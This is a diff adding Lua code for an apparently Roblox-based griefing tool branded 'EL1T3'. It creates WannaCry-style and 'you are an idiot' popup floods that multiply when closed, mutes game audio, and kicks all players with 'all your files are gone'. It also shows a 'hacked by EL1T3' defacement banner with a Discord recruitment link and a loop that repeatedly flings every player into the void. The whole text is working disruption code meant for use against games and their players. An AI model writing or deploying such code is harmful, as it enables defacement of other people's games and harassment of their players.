+		wcClearGuiContainer(contextPlayer:FindFirstChildOfClass("PlayerGui"))
+	end
+end
+
+local function triggerWannaCryPopups(contextPlayer)
+	cleanWannaCryPopups(contextPlayer)
+	wcActive = true
+	wcSessionId += 1
+	local currentId = wcSessionId
+	local t0 = wcNowClock()
+	wcEndClock = t0 + WANNACRY_CONFIG.DURATION_SEC
+	wcLostEndClock = t0 + WANNACRY_CONFIG.LOST_DURATION_SEC
+
+	wcSetSoundsMuted(true)
+	wcMuteConn = workspace.DescendantAdded:Connect(function(obj)
+		if wcActive and wcSessionId == currentId and obj:IsA("Sound") and obj.Name ~= "EL1T3_WannaCrySound" then
+			task.defer(function()
+				if obj and obj.Parent then
+					wcSavedVolumes[obj] = obj.Volume
+					pcall(function() obj.Volume = 0; obj.Playing = false end)
+				end
+			end)
+		end
+	end)
+
+	if IS_SERVER then
+		for _, plr in ipairs(Players:GetPlayers()) do
+			task.spawn(wcMountForPlayer, plr, currentId)
+		end
+	elseif player then
+		task.spawn(wcMountForPlayer, player, currentId)
+	end
+
+	task.spawn(function()
+		while wcActive and wcSessionId == currentId do
+			if (wcEndClock - wcNowClock()) <= 0 then break end
+			task.wait(0.25)
+		end
+		if not wcActive or wcSessionId ~= currentId then return end
+		wcActive = false
+		if not WANNACRY_CONFIG.KICK_ON_TIMEOUT then return end
+		local kickMsg = WANNACRY_CONFIG.SHUTDOWN_MSG or "all your files are gone"
+		if type(executeContextKick) == "function" then
+			executeContextKick(player, kickMsg, kickMsg)
+		elseif type(kickAllPlayersNow) == "function" then
+			kickAllPlayersNow(kickMsg)
+		else
+			for _, plr in ipairs(Players:GetPlayers()) do
+				task.spawn(function() pcall(function() plr:Kick(kickMsg) end) end)
+			end
+			pcall(function()
+				Players.PlayerAdded:Connect(function(plr)
+					pcall(function() plr:Kick(kickMsg) end)
+				end)
+			end)
+		end
+	end)
+end
+
+-- ============================================================================
+-- YOU ARE ARE IDIOTS POPUPS SYSTEM (bez pozadi, blikajici text a smajlici)
+-- ============================================================================
+local IDIOT_CONFIG = {
+	SOUND_ID = "rbxassetid://3200130016",
+	VOLUME = 10,
+	MAX_WINDOWS = 40,
+	DRAGGABLE_WINDOWS = true,
+	AUTO_MOVE_WINDOWS = true,
+	MOVE_SPEED_MULT = 0.9,
+	SPAM_BOOST_PER_WIN = 0.05,
+	SPAM_BOOST_MAX = 1.4,
+	BOUNCE_STEP_WAIT = 0.05,
+	AUTO_SPAWN_IDLE = true,
+	IDLE_SPAWN_INTERVAL = 4.0,
+	IDLE_SPAWN_COUNT = 1,
+	BLINK_INTERVAL = 0.35,
+	VIRTUAL_WIDTH = 1366,
+	VIRTUAL_HEIGHT = 768,
+	WIN_WIDTH = 340,
+	WIN_HEIGHT = 210,
+}
+
+local idiotActive = false
+local idiotSessionId = 0
+local idiotLoops = {}
+
+local function idiotPlaySound(parent)
+	pcall(function()
+		local snd = Instance.new("Sound")
+		snd.Name = "EL1T3_IdiotSound"
+		snd.SoundId = IDIOT_CONFIG.SOUND_ID
+		snd.Volume = IDIOT_CONFIG.VOLUME
+		snd.Looped = false
+		snd.Parent = parent or workspace
+		snd:Play()
+		snd.Ended:Connect(function() pcall(function() snd:Destroy() end) end)
+		task.delay(15, function()
+			if snd and snd.Parent then pcall(function() snd:Destroy() end) end
+		end)
+	end)
+end
+
+local function idiotClearGuiContainer(container)
+	if not container then return end
+	local g = container:FindFirstChild("EL1T3_IDIOT_POPUPS")
+	if g then pcall(function() g:Destroy() end) end
+end
+
+local function idiotCountWindows(holder)
+	local count = 0
+	for _, child in ipairs(holder:GetChildren()) do
+		if child:IsA("Frame") and child.Name:find("IdiotWin_", 1, true) then count += 1 end
+	end
+	return count
+end
+
+local function idiotFullScreenPos(index, w, h)
+	local cols, rows = 4, 3
+	local slot = (index - 1) % (cols * rows)
+	local col = slot % cols
+	local row = math.floor(slot / cols)
+	local spanX = math.max(80, IDIOT_CONFIG.VIRTUAL_WIDTH - w - 16)
+	local spanY = math.max(60, IDIOT_CONFIG.VIRTUAL_HEIGHT - h - 16)
+	return 8 + (col / math.max(1, cols - 1)) * spanX, 8 + (row / math.max(1, rows - 1)) * spanY
+end
+
+local function idiotCreatePopupWindow(holder, index, currentId, onUserAction, onCloseSpawnMore)
+	if idiotCountWindows(holder) >= IDIOT_CONFIG.MAX_WINDOWS then return nil end
+	local w, h = IDIOT_CONFIG.WIN_WIDTH, IDIOT_CONFIG.WIN_HEIGHT
+	local zBase = 20 + math.min(idiotCountWindows(holder), 40) * 5
+
+	local win = Instance.new("Frame")
+	win.Name = "IdiotWin_" .. tostring(index)
+	win.Size = UDim2.new(0, w, 0, h)
+
+	local startX, startY = idiotFullScreenPos(index, w, h)
+	if index == 1 then
+		startX = math.floor((IDIOT_CONFIG.VIRTUAL_WIDTH - w) * 0.5)
+		startY = math.floor((IDIOT_CONFIG.VIRTUAL_HEIGHT - h) * 0.5)
+	end
+
+	local angle = (index * 1.25) + (math.random() * 0.7 - 0.35)
+	local baseSpeed = 110 + math.random(10, 35)
+	local baseVx = math.cos(angle) * baseSpeed
+	local baseVy = math.sin(angle) * baseSpeed * 0.8
+
+	win:SetAttribute("PosX", startX)
+	win:SetAttribute("PosY", startY)
+	win:SetAttribute("VelX", baseVx)
+	win:SetAttribute("VelY", baseVy)
+	win.Position = UDim2.new(startX / IDIOT_CONFIG.VIRTUAL_WIDTH, 0, startY / IDIOT_CONFIG.VIRTUAL_HEIGHT, 0)
+	win.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+	win.BorderSizePixel = 2
+	win.BorderColor3 = Color3.fromRGB(160, 160, 160)
+	win.Active = IDIOT_CONFIG.DRAGGABLE_WINDOWS
+	win.Draggable = IDIOT_CONFIG.DRAGGABLE_WINDOWS
+	win.ZIndex = zBase
+	win.Parent = holder
+
+	win.InputBegan:Connect(function(input)
+		if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+			if onUserAction then onUserAction() end
+		end
+	end)
+
+	local topBar = Instance.new("Frame")
+	topBar.Size = UDim2.new(1, 0, 0, 26)
+	topBar.BackgroundColor3 = Color3.fromRGB(245, 245, 245)
+	topBar.BorderSizePixel = 1
+	topBar.BorderColor3 = Color3.fromRGB(200, 200, 200)
+	topBar.ZIndex = zBase + 1
+	topBar.Parent = win
+
+	local title = Instance.new("TextLabel")
+	title.Size = UDim2.new(1, -36, 1, 0)
+	title.Position = UDim2.new(0, 8, 0, 0)
+	title.BackgroundTransparency = 1
+	title.Text = "You are are idiots"
+	title.TextColor3 = Color3.fromRGB(0, 0, 0)
+	title.Font = Enum.Font.SourceSans
+	title.TextSize = 15
+	title.TextXAlignment = Enum.TextXAlignment.Left
+	title.ZIndex = zBase + 2
+	title.Parent = topBar
+
+	local closeBtn = Instance.new("TextButton")
+	closeBtn.Size = UDim2.new(0, 26, 0, 24)
+	closeBtn.Position = UDim2.new(1, -27, 0, 1)
+	closeBtn.BackgroundColor3 = Color3.fromRGB(245, 245, 245)
+	closeBtn.BorderSizePixel = 0
+	closeBtn.Text = "X"
+	closeBtn.TextColor3 = Color3.fromRGB(80, 80, 80)
+	closeBtn.Font = Enum.Font.Gotham
+	closeBtn.TextSize = 14
+	closeBtn.ZIndex = zBase + 3
+	closeBtn.Parent = topBar
+
+	local content = Instance.new("Frame")
+	content.Size = UDim2.new(1, 0, 1, -26)
+	content.Position = UDim2.new(0, 0, 0, 26)
+	content.BackgroundTransparency = 1
+	content.ZIndex = zBase + 1
+	content.Parent = win
+
+	local mainText = Instance.new("TextLabel")
+	mainText.Size = UDim2.new(1, -20, 0, 56)
+	mainText.Position = UDim2.new(0, 10, 0, 26)
+	mainText.BackgroundTransparency = 1
+	mainText.Text = "you are an idiot"
+	mainText.TextColor3 = Color3.fromRGB(0, 0, 0)
+	mainText.Font = Enum.Font.SourceSansBold
+	mainText.TextSize = 36
+	mainText.ZIndex = zBase + 2
+	mainText.Parent = content
+
+	local smilesLbl = Instance.new("TextLabel")
+	smilesLbl.Size = UDim2.new(1, -20, 0, 64)
+	smilesLbl.Position = UDim2.new(0, 10, 0, 86)
+	smilesLbl.BackgroundTransparency = 1
+	smilesLbl.Text = "☺   ☺   ☺"
+	smilesLbl.TextColor3 = Color3.fromRGB(0, 0, 0)
+	smilesLbl.Font = Enum.Font.SourceSans
+	smilesLbl.TextSize = 48
+	smilesLbl.ZIndex = zBase + 2
+	smilesLbl.Parent = content
+
+	local blinkThread = task.spawn(function()
+		local visible = true
+		while idiotActive and idiotSessionId == currentId and win.Parent and holder.Parent do
+			visible = not visible
+			mainText.Visible = visible
+			smilesLbl.Visible = visible
+			task.wait(IDIOT_CONFIG.BLINK_INTERVAL)
+		end
+	end)
+	table.insert(idiotLoops, blinkThread)
+
+	closeBtn.MouseButton1Click:Connect(function()
+		if not idiotActive or idiotSessionId ~= currentId then return end
+		if onUserAction then onUserAction() end
+		idiotPlaySound(holder)
+		pcall(function() win:Destroy() end)
+		if onCloseSpawnMore then onCloseSpawnMore(3) end
+	end)
+
+	if IDIOT_CONFIG.AUTO_MOVE_WINDOWS then
+		local lastStep, driftTimer = os.clock(), 0
+		local moveThread = task.spawn(function()
+			while idiotActive and idiotSessionId == currentId and win.Parent and holder.Parent do
+				local now = os.clock()
+				local dt = math.min(0.15, now - lastStep)
+				lastStep = now
+				driftTimer += dt
+
+				local maxX = math.max(4, IDIOT_CONFIG.VIRTUAL_WIDTH - w - 4)
+				local maxY = math.max(4, IDIOT_CONFIG.VIRTUAL_HEIGHT - h - 4)
+
+				local winCount = idiotCountWindows(holder)
+				local spamBoost = 1 + math.min(IDIOT_CONFIG.SPAM_BOOST_MAX, math.max(0, winCount - 1) * IDIOT_CONFIG.SPAM_BOOST_PER_WIN)
+				local speed = IDIOT_CONFIG.MOVE_SPEED_MULT * spamBoost
+
+				local px = win:GetAttribute("PosX") or startX
+				local py = win:GetAttribute("PosY") or startY
+				local vx = win:GetAttribute("VelX") or baseVx
+				local vy = win:GetAttribute("VelY") or baseVy
+
+				if driftTimer >= 3.0 then
+					driftTimer = 0
+					local turn = (math.random() * 0.55 - 0.275)
+					local cosT, sinT = math.cos(turn), math.sin(turn)
+					vx, vy = vx * cosT - vy * sinT, vx * sinT + vy * cosT
+				end
+
+				px += vx * speed * dt
+				py += vy * speed * dt
+
+				if px <= 4 then px = 4; vx = math.abs(vx)
+				elseif px >= maxX then px = maxX; vx = -math.abs(vx) end
+				if py <= 4 then py = 4; vy = math.abs(vy)
+				elseif py >= maxY then py = maxY; vy = -math.abs(vy) end
+
+				win:SetAttribute("PosX", px)
+				win:SetAttribute("PosY", py)
+				win:SetAttribute("VelX", vx)
+				win:SetAttribute("VelY", vy)
+				win.Position = UDim2.new(px / IDIOT_CONFIG.VIRTUAL_WIDTH, 0, py / IDIOT_CONFIG.VIRTUAL_HEIGHT, 0)
+				task.wait(IDIOT_CONFIG.BOUNCE_STEP_WAIT)
+			end
+		end)
+		table.insert(idiotLoops, moveThread)
+	end
+
+	return win
+end
+
+local function idiotMountForPlayer(plr, currentId)
+	local pg = plr:FindFirstChildOfClass("PlayerGui") or plr:WaitForChild("PlayerGui", 8)
+	if not pg or not idiotActive or idiotSessionId ~= currentId then return end
+
+	idiotClearGuiContainer(pg)
+
+	local popGui = Instance.new("ScreenGui")
+	popGui.Name = "EL1T3_IDIOT_POPUPS"
+	popGui.DisplayOrder = 955
+	popGui.ResetOnSpawn = false
+	popGui.IgnoreGuiInset = true
+	popGui.Parent = pg
+
+	local holder = Instance.new("Frame")
+	holder.Name = "Holder"
+	holder.Size = UDim2.new(1, 0, 1, 0)
+	holder.BackgroundTransparency = 1
+	holder.Parent = popGui
+
+	local nextIndex, lastActionClock = 0, os.clock()
+	local function markAction() lastActionClock = os.clock() end
+
+	local function spawnBatch(n)
+		for _ = 1, n do
+			nextIndex += 1
+			pcall(idiotCreatePopupWindow, holder, nextIndex, currentId, markAction, spawnBatch)
+		end
+	end
+
+	idiotPlaySound(holder)
+	spawnBatch(1)
+
+	if IDIOT_CONFIG.AUTO_SPAWN_IDLE then
+		local idleThread = task.spawn(function()
+			while idiotActive and idiotSessionId == currentId and popGui.Parent do
+				task.wait(1)
+				if (os.clock() - lastActionClock) >= IDIOT_CONFIG.IDLE_SPAWN_INTERVAL then
+					lastActionClock = os.clock()
+					if idiotCountWindows(holder) < IDIOT_CONFIG.MAX_WINDOWS then
+						idiotPlaySound(holder)
+						spawnBatch(IDIOT_CONFIG.IDLE_SPAWN_COUNT)
+					end
+				end
+			end
+		end)
+		table.insert(idiotLoops, idleThread)
+	end
+end
+
+local function cleanIdiotPopups(contextPlayer)
+	idiotActive = false
+	idiotSessionId += 1
+	for _, th in ipairs(idiotLoops) do pcall(task.cancel, th) end
+	table.clear(idiotLoops)
+
+	if IS_SERVER then
+		for _, plr in ipairs(Players:GetPlayers()) do
+			idiotClearGuiContainer(plr:FindFirstChildOfClass("PlayerGui"))
+		end
+	elseif player then
+		idiotClearGuiContainer(player:FindFirstChildOfClass("PlayerGui"))
+	end
+	if contextPlayer then
+		idiotClearGuiContainer(contextPlayer:FindFirstChildOfClass("PlayerGui"))
+	end
+end
+
+local function triggerIdiotPopups(contextPlayer)
+	cleanIdiotPopups(contextPlayer)
+	idiotActive = true
+	idiotSessionId += 1
+	local currentId = idiotSessionId
+
+	if IS_SERVER then
+		for _, plr in ipairs(Players:GetPlayers()) do
+			task.spawn(idiotMountForPlayer, plr, currentId)
+		end
+	elseif player then
+		task.spawn(idiotMountForPlayer, player, currentId)
+	end
+end
+
+-- ============================================================================
+-- EL1T3 POP UPS SYSTEM (zeleny vzhled jako Idiot popups, Team EL1T3, 3x 1x decal, sound)
+-- ============================================================================
+local EL1T3_POPUP_CONFIG = {
+	DECAL_ID = "rbxassetid://129522351925015",
+	SOUND_ID = "rbxassetid://133843340754810",
+	VOLUME = 10,
+	MAX_WINDOWS = 40,
+	DRAGGABLE_WINDOWS = true,
+	AUTO_MOVE_WINDOWS = true,
+	MOVE_SPEED_MULT = 0.85,
+	SPAM_BOOST_PER_WIN = 0.05,
+	SPAM_BOOST_MAX = 1.35,
+	BOUNCE_STEP_WAIT = 0.05,
+	AUTO_SPAWN_IDLE = true,
+	IDLE_SPAWN_INTERVAL = 3.5,
+	IDLE_SPAWN_COUNT = 1,
+	BLINK_INTERVAL = 0.4,
+	VIRTUAL_WIDTH = 1366,
+	VIRTUAL_HEIGHT = 768,
+	WIN_WIDTH = 380,
+	WIN_HEIGHT = 250,
+}
+
+local el1t3PopActive = false
+local el1t3PopSessionId = 0
+local el1t3PopLoops = {}
+
+local function el1t3PlaySound(parent)
+	pcall(function()
+		local snd = Instance.new("Sound")
+		snd.Name = "EL1T3_PopupSound"
+		snd.SoundId = EL1T3_POPUP_CONFIG.SOUND_ID
+		snd.Volume = EL1T3_POPUP_CONFIG.VOLUME
+		snd.Looped = false
+		snd.Parent = parent or workspace
+		snd:Play()
+		snd.Ended:Connect(function() pcall(function() snd:Destroy() end) end)
+		task.delay(15, function()
+			if snd and snd.Parent then pcall(function() snd:Destroy() end) end
+		end)
+	end)
+end
+
+local function el1t3ClearGuiContainer(container)
+	if not container then return end
+	local g = container:FindFirstChild("EL1T3_CUSTOM_POPUPS")
+	if g then pcall(function() g:Destroy() end) end
+end
+
+local function el1t3CountWindows(holder)
+	local count = 0
+	for _, child in ipairs(holder:GetChildren()) do
+		if child:IsA("Frame") and child.Name:find("EL1T3Win_", 1, true) then count += 1 end
+	end
+	return count
+end
+
+local function el1t3FullScreenPos(index, w, h)
+	local cols, rows = 4, 3
+	local slot = (index - 1) % (cols * rows)
+	local col = slot % cols
+	local row = math.floor(slot / cols)
+	local spanX = math.max(80, EL1T3_POPUP_CONFIG.VIRTUAL_WIDTH - w - 16)
+	local spanY = math.max(60, EL1T3_POPUP_CONFIG.VIRTUAL_HEIGHT - h - 16)
+	return 8 + (col / math.max(1, cols - 1)) * spanX, 8 + (row / math.max(1, rows - 1)) * spanY
+end
+
+local function el1t3CreatePopupWindow(holder, index, currentId, onUserAction, onCloseSpawnMore)
+	if el1t3CountWindows(holder) >= EL1T3_POPUP_CONFIG.MAX_WINDOWS then return nil end
+	local w, h = EL1T3_POPUP_CONFIG.WIN_WIDTH, EL1T3_POPUP_CONFIG.WIN_HEIGHT
+	local zBase = 20 + math.min(el1t3CountWindows(holder), 40) * 5
+
+	local win = Instance.new("Frame")
+	win.Name = "EL1T3Win_" .. tostring(index)
+	win.Size = UDim2.new(0, w, 0, h)
+
+	local startX, startY = el1t3FullScreenPos(index, w, h)
+	if index == 1 then
+		startX = math.floor((EL1T3_POPUP_CONFIG.VIRTUAL_WIDTH - w) * 0.5)
+		startY = math.floor((EL1T3_POPUP_CONFIG.VIRTUAL_HEIGHT - h) * 0.5)
+	end
+
+	local angle = (index * 1.35) + (math.random() * 0.7 - 0.35)
+	local baseSpeed = 100 + math.random(12, 32)
+	local baseVx = math.cos(angle) * baseSpeed
+	local baseVy = math.sin(angle) * baseSpeed * 0.78
+
+	win:SetAttribute("PosX", startX)
+	win:SetAttribute("PosY", startY)
+	win:SetAttribute("VelX", baseVx)
+	win:SetAttribute("VelY", baseVy)
+	win.Position = UDim2.new(startX / EL1T3_POPUP_CONFIG.VIRTUAL_WIDTH, 0, startY / EL1T3_POPUP_CONFIG.VIRTUAL_HEIGHT, 0)
+	win.BackgroundColor3 = Color3.fromRGB(16, 68, 24)
+	win.BorderSizePixel = 2
+	win.BorderColor3 = Color3.fromRGB(0, 255, 65)
+	win.Active = EL1T3_POPUP_CONFIG.DRAGGABLE_WINDOWS
+	win.Draggable = EL1T3_POPUP_CONFIG.DRAGGABLE_WINDOWS
+	win.ZIndex = zBase
+	win.Parent = holder
+
+	win.InputBegan:Connect(function(input)
+		if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+			if onUserAction then onUserAction() end
+		end
+	end)
+
+	local topBar = Instance.new("Frame")
+	topBar.Size = UDim2.new(1, 0, 0, 28)
+	topBar.BackgroundColor3 = Color3.fromRGB(10, 145, 38)
+	topBar.BorderSizePixel = 1
+	topBar.BorderColor3 = Color3.fromRGB(120, 255, 140)
+	topBar.ZIndex = zBase + 1
+	topBar.Parent = win
+
+	local title = Instance.new("TextLabel")
+	title.Size = UDim2.new(1, -40, 1, 0)
+	title.Position = UDim2.new(0, 8, 0, 0)
+	title.BackgroundTransparency = 1
+	title.Text = "Team EL1T3"
+	title.TextColor3 = Color3.fromRGB(235, 255, 235)
+	title.TextStrokeColor3 = Color3.fromRGB(0, 0, 0)
+	title.TextStrokeTransparency = 0.2
+	title.Font = Enum.Font.Code
+	title.TextSize = 15
+	title.TextXAlignment = Enum.TextXAlignment.Left
+	title.ZIndex = zBase + 2
+	title.Parent = topBar
+
+	local closeBtn = Instance.new("TextButton")
+	closeBtn.Size = UDim2.new(0, 26, 0, 24)
+	closeBtn.Position = UDim2.new(1, -27, 0, 2)
+	closeBtn.BackgroundColor3 = Color3.fromRGB(20, 185, 55)
+	closeBtn.BorderSizePixel = 1
+	closeBtn.BorderColor3 = Color3.fromRGB(180, 255, 190)
+	closeBtn.Text = "X"
+	closeBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
+	closeBtn.Font = Enum.Font.GothamBold
+	closeBtn.TextSize = 14
+	closeBtn.ZIndex = zBase + 3
+	closeBtn.Parent = topBar
+
+	local content = Instance.new("Frame")
+	content.Size = UDim2.new(1, 0, 1, -28)
+	content.Position = UDim2.new(0, 0, 0, 28)
+	content.BackgroundColor3 = Color3.fromRGB(12, 48, 18)
+	content.BorderSizePixel = 0
+	content.ZIndex = zBase + 1
+	content.Parent = win
+
+	local mainText = Instance.new("TextLabel")
+	mainText.Size = UDim2.new(1, -16, 0, 96)
+	mainText.Position = UDim2.new(0, 8, 0, 8)
+	mainText.BackgroundTransparency = 1
+	mainText.Text = "This shitty game was hacked by EL1T3\nJoin EL1T3 Team Now\n" .. DISCORD_LINK
+	mainText.TextColor3 = Color3.fromRGB(120, 255, 135)
+	mainText.TextStrokeColor3 = Color3.fromRGB(0, 0, 0)
+	mainText.TextStrokeTransparency = 0
+	mainText.Font = Enum.Font.GothamBold
+	mainText.TextSize = 17
+	mainText.TextWrapped = true
+	mainText.ZIndex = zBase + 2
+	mainText.Parent = content
+
+	local decals = {}
+	for dIdx = 1, 3 do
+		local img = Instance.new("ImageLabel")
+		img.Name = "Decal1x_" .. tostring(dIdx)
+		img.AnchorPoint = Vector2.new(0.5, 0.5)
+		img.Size = UDim2.new(0, 74, 0, 74)
+		img.Position = UDim2.new(0.2 + (dIdx - 1) * 0.3, 0, 0.72, 0)
+		img.BackgroundTransparency = 1
+		img.Image = EL1T3_POPUP_CONFIG.DECAL_ID
+		img.ScaleType = Enum.ScaleType.Fit
+		img.ZIndex = zBase + 2
+		img.Parent = content
+		table.insert(decals, { img = img, baseX = 0.2 + (dIdx - 1) * 0.3, baseY = 0.72, phase = dIdx * 1.4 })
+	end
+
+	local blinkThread = task.spawn(function()
+		local visible = true
+		local t0 = os.clock()
+		while el1t3PopActive and el1t3PopSessionId == currentId and win.Parent and holder.Parent do
+			visible = not visible
+			mainText.Visible = visible
+			local now = os.clock() - t0
+			for _, d in ipairs(decals) do
+				if d.img and d.img.Parent then
+					d.img.Position = UDim2.new(d.baseX + math.sin(now * 2.2 + d.phase) * 0.035, 0, d.baseY + math.cos(now * 2.8 + d.phase) * 0.045, 0)
+					d.img.Rotation = math.sin(now * 2.0 + d.phase) * 10
+				end
+			end
+			task.wait(EL1T3_POPUP_CONFIG.BLINK_INTERVAL)
+		end
+	end)
+	table.insert(el1t3PopLoops, blinkThread)
+
+	closeBtn.MouseButton1Click:Connect(function()
+		if not el1t3PopActive or el1t3PopSessionId ~= currentId then return end
+		if onUserAction then onUserAction() end
+		el1t3PlaySound(holder)
+		pcall(function() win:Destroy() end)
+		if onCloseSpawnMore then onCloseSpawnMore(2) end
+	end)
+
+	if EL1T3_POPUP_CONFIG.AUTO_MOVE_WINDOWS then
+		local lastStep, driftTimer = os.clock(), 0
+		local moveThread = task.spawn(function()
+			while el1t3PopActive and el1t3PopSessionId == currentId and win.Parent and holder.Parent do
+				local now = os.clock()
+				local dt = math.min(0.15, now - lastStep)
+				lastStep = now
+				driftTimer += dt
+
+				local maxX = math.max(4, EL1T3_POPUP_CONFIG.VIRTUAL_WIDTH - w - 4)
+				local maxY = math.max(4, EL1T3_POPUP_CONFIG.VIRTUAL_HEIGHT - h - 4)
+
+				local winCount = el1t3CountWindows(holder)
+				local spamBoost = 1 + math.min(EL1T3_POPUP_CONFIG.SPAM_BOOST_MAX, math.max(0, winCount - 1) * EL1T3_POPUP_CONFIG.SPAM_BOOST_PER_WIN)
+				local speed = EL1T3_POPUP_CONFIG.MOVE_SPEED_MULT * spamBoost
+
+				local px = win:GetAttribute("PosX") or startX
+				local py = win:GetAttribute("PosY") or startY
+				local vx = win:GetAttribute("VelX") or baseVx
+				local vy = win:GetAttribute("VelY") or baseVy
+
+				if driftTimer >= 3.0 then
+					driftTimer = 0
+					local turn = (math.random() * 0.55 - 0.275)
+					local cosT, sinT = math.cos(turn), math.sin(turn)
+					vx, vy = vx * cosT - vy * sinT, vx * sinT + vy * cosT
+				end
+
+				px += vx * speed * dt
+				py += vy * speed * dt
+
+				if px <= 4 then px = 4; vx = math.abs(vx)
+				elseif px >= maxX then px = maxX; vx = -math.abs(vx) end
+				if py <= 4 then py = 4; vy = math.abs(vy)
+				elseif py >= maxY then py = maxY; vy = -math.abs(vy) end
+
+				win:SetAttribute("PosX", px)
+				win:SetAttribute("PosY", py)
+				win:SetAttribute("VelX", vx)
+				win:SetAttribute("VelY", vy)
+				win.Position = UDim2.new(px / EL1T3_POPUP_CONFIG.VIRTUAL_WIDTH, 0, py / EL1T3_POPUP_CONFIG.VIRTUAL_HEIGHT, 0)
+				task.wait(EL1T3_POPUP_CONFIG.BOUNCE_STEP_WAIT)
+			end
+		end)
+		table.insert(el1t3PopLoops, moveThread)
+	end
+
+	return win
+end
+
+local function el1t3MountForPlayer(plr, currentId)
+	local pg = plr:FindFirstChildOfClass("PlayerGui") or plr:WaitForChild("PlayerGui", 8)
+	if not pg or not el1t3PopActive or el1t3PopSessionId ~= currentId then return end
+
+	el1t3ClearGuiContainer(pg)
+
+	local popGui = Instance.new("ScreenGui")
+	popGui.Name = "EL1T3_CUSTOM_POPUPS"
+	popGui.DisplayOrder = 960
+	popGui.ResetOnSpawn = false
+	popGui.IgnoreGuiInset = true
+	popGui.Parent = pg
+
+	local holder = Instance.new("Frame")
+	holder.Name = "Holder"
+	holder.Size = UDim2.new(1, 0, 1, 0)
+	holder.BackgroundTransparency = 1
+	holder.Parent = popGui
+
+	local nextIndex, lastActionClock = 0, os.clock()
+	local function markAction() lastActionClock = os.clock() end
+
+	local function spawnBatch(n)
+		for _ = 1, n do
+			nextIndex += 1
+			pcall(el1t3CreatePopupWindow, holder, nextIndex, currentId, markAction, spawnBatch)
+		end
+	end
+
+	el1t3PlaySound(holder)
+	spawnBatch(1)
+
+	if EL1T3_POPUP_CONFIG.AUTO_SPAWN_IDLE then
+		local idleThread = task.spawn(function()
+			while el1t3PopActive and el1t3PopSessionId == currentId and popGui.Parent do
+				task.wait(1)
+				if (os.clock() - lastActionClock) >= EL1T3_POPUP_CONFIG.IDLE_SPAWN_INTERVAL then
+					lastActionClock = os.clock()
+					if el1t3CountWindows(holder) < EL1T3_POPUP_CONFIG.MAX_WINDOWS then
+						el1t3PlaySound(holder)
+						spawnBatch(EL1T3_POPUP_CONFIG.IDLE_SPAWN_COUNT)
+					end
+				end
+			end
+		end)
+		table.insert(el1t3PopLoops, idleThread)
+	end
+end
+
+local function cleanEl1t3Popups(contextPlayer)
+	el1t3PopActive = false
+	el1t3PopSessionId += 1
+	for _, th in ipairs(el1t3PopLoops) do pcall(task.cancel, th) end
+	table.clear(el1t3PopLoops)
+
+	if IS_SERVER then
+		for _, plr in ipairs(Players:GetPlayers()) do
+			el1t3ClearGuiContainer(plr:FindFirstChildOfClass("PlayerGui"))
+		end
+	elseif player then
+		el1t3ClearGuiContainer(player:FindFirstChildOfClass("PlayerGui"))
+	end
+	if contextPlayer then
+		el1t3ClearGuiContainer(contextPlayer:FindFirstChildOfClass("PlayerGui"))
+	end
+end
+
+local function triggerEl1t3Popups(contextPlayer)
+	cleanEl1t3Popups(contextPlayer)
+	el1t3PopActive = true
+	el1t3PopSessionId += 1
+	local currentId = el1t3PopSessionId
+
+	if IS_SERVER then
+		for _, plr in ipairs(Players:GetPlayers()) do
+			task.spawn(el1t3MountForPlayer, plr, currentId)
+		end
+	elseif player then
+		task.spawn(el1t3MountForPlayer, player, currentId)
+	end
+end
+
+
+local voidPurgeActive = false
+local voidPurgeToken = 0
+
+local VOID_PURGE_SKIES = {
+	{ name = "EL1T3_VoidPurge_1x_Sky", tex = DECAL_ID, fallback = DECAL_ID },
+	{ name = "EL1T3_VoidPurge_Old1x_Sky", tex = OLD_1X_LEGACY_ID, fallback = OLD_1X_DECAL_ID },
+	{ name = "EL1T3_VoidPurge_Team1x_Sky", tex = TEAM_EL1T3_DECAL_ID, fallback = TEAM_EL1T3_DECAL_ID },
+}
+
+local VOID_PURGE_PHONKS = {
+	MANGO_PHONK_ID,
+	PHONK_1_ID,
+	PHONK_2_ID,
+	PHONK_3_ID,
+}
+
+local function startVoidDeathLoop(token)
+	task.spawn(function()
+		while voidPurgeActive and voidPurgeToken == token do
+			local voidY = (workspace.FallenPartsDestroyHeight or -500) + 45
+			if voidY > -120 then voidY = -180 end
+
+			for _, plr in ipairs(Players:GetPlayers()) do
+				pcall(function()
+					local char = plr.Character
+					if not char or not char.Parent then
+						if IS_SERVER then plr:LoadCharacter() end
+						return
+					end
+					local hrp = char:FindFirstChild("HumanoidRootPart") or char:FindFirstChildWhichIsA("BasePart")
+					local hum = char:FindFirstChildOfClass("Humanoid")
+					if hum then
+						hum.Sit = false
+						hum.PlatformStand = false
+						if hum.Health <= 0 and IS_SERVER then
+							plr:LoadCharacter()
+							return
+						end
+					end
+					if hrp then
+						hrp.Anchored = false
+						if hrp.Position.Y > voidY + 80 or hrp.Position.Y < voidY - 120 then
+							hrp.CFrame = CFrame.new(math.random(-12, 12), voidY + 60, math.random(-12, 12))
+						end
+						hrp.AssemblyLinearVelocity = Vector3.new(0, -140, 0)
+					end
+				end)
+			end
+			task.wait(0.45)
+		end
+	end)
+end
+
+local allowedOwners = {}
+
+local function registerAllowedOwner(plr)
+	if plr and plr:IsA("Player") and isAllowedPlayer(plr) then allowedOwners[plr] = true end
+end
+
+local function unregisterAllowedOwner(plr)
+	if plr then allowedOwners[plr] = nil end
+end
+
+local function normalizeAssetId(rawId)
+	if type(rawId) == "string" and rawId:sub(1, 7) == "http://" then return rawId end
+	local digits = tostring(rawId or ""):match("(%d+)")
+	return (digits and digits ~= "") and ("rbxassetid://" .. digits) or nil
+end
+
+local function isOld1xTexture(tex)
+	return type(tex) == "string" and (tex == OLD_1X_DECAL_ID or tex == OLD_1X_LEGACY_ID or tex:find(OLD_1X_ASSET_ID, 1, true) ~= nil)
+end
+
+local function findInvokerPlayer()
+	if IS_CLIENT and player then return player end
+	for plr in pairs(allowedOwners) do
+		if plr and plr.Parent == Players and isAllowedPlayer(plr) then return plr end
+	end
+	for _, plr in ipairs(Players:GetPlayers()) do
+		if isAllowedPlayer(plr) then return plr end
+	end
+	return nil
+end
+
+local function getInvokerName(fallbackPlr)
+	if fallbackPlr and isAllowedPlayer(fallbackPlr) and fallbackPlr.Name ~= "" then return fallbackPlr.Name end
+	local inv = findInvokerPlayer()
+	if inv and inv.Name ~= "" then return inv.Name end
